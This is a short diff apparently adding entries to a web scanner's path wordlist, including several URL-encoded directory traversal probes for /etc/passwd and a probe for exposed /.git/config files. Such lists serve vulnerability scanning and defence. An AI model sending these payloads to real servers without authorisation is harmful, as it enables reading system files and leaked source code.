@@ -47,3 +47,13 @@
 /api/system/fileDownload?file=/etc/passwd
 /index.php/guest/get/get_file/..%2f..%2fipconfig.php
 /api/app-icons/..%2F..%2F..%2F..%2Fetc%2Fpasswd
+/{{to_lower(rand_text_alpha(8))}}
+/.git/config
+/public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
+/error/assets/%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/error/assets/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/cards/_static_/../../../../../../../../../../../../etc/passwd
+/local/custom_ui/../../../../../../../../../../../../etc/passwd
